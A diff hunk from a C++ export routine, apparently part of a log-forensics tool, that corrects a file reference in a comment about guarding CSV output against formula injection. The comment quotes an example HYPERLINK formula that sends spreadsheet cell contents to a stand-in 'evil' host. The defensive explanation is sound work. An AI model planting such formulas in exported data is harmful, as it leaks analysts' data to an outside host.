@@ -658,7 +658,7 @@ std::string csv_escape(const std::string& field) {
     // Guard against CSV/formula injection (CWE-1236). Several export columns
     // carry attacker-controlled strings - most notably events.user, which is
     // the SSH username an attacker *attempted* to log in with (see
-    // SshDetector::handle_line in engine.cpp), accepted verbatim as long as
+    // SshDetector::handle_line in log_detectors.h), accepted verbatim as long as
     // it's non-whitespace. A crafted value like `=HYPERLINK("http://evil/?"
     // &A1,"x")` would be evaluated as a formula if an analyst opens this
     // CSV in Excel/LibreOffice/Sheets, which is exactly the forensics
